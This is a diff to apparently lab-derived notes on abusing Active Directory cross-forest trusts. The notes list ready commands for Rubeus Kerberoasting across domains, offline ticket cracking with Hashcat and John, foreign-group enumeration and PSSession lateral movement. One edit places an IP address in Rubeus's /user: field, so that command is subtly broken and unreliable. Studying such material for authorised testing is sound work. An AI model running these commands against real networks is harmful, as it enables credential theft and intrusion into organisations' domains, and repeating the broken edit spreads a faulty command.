@@ -252,7 +252,7 @@ CROSS-FOREST TRUST ABUSE WORKFLOW
 │
 ├── 3. EXECUTE ATTACK
 │    ├── Vector A: Test PSSession with reused credentials (Foreign Group)
-│    └── Vector B: .\Rubeus.exe kerberoast /domain:<trusted> /user:<target>
+│    └── Vector B: .\Rubeus.exe kerberoast /domain:<trusted> /user:172.16.5.25
 │
 ├── 4. CRACK & PIVOT
 │    └── Hashcat (Mode 13100) → Gain cleartext → Access target forest
@@ -271,7 +271,7 @@ CROSS-FOREST TRUST ABUSE WORKFLOW
 | **Enum Foreign Group Members** | `Get-DomainForeignGroupMember -Domain FREIGHTLOGISTICS.LOCAL` |
 | **Convert Foreign SID** | `Convert-SidToName S-1-5-21-...-500` |
 | **Cross-Forest Kerberoast** | `.\Rubeus.exe kerberoast /domain:FREIGHTLOGISTICS.LOCAL /user:mssqlsvc /nowrap` |
-| **Test Cross-Forest Auth** | `Enter-PSSession -ComputerName <target_dc> -Credential <domain>\<user>` |
+| **Test Cross-Forest Auth** | `Enter-PSSession -ComputerName <target_dc> -Credential inlanefreight.local\forend` |
 | **Hashcat Kerberoast** | `hashcat -m 13100 hash.txt /usr/share/wordlists/rockyou.txt` |
 | **John Kerberoast** | `john --format=krb5tgs hash.txt --wordlist=/usr/share/wordlists/rockyou.txt` |
 | **Purge Tickets** | `klist purge` |
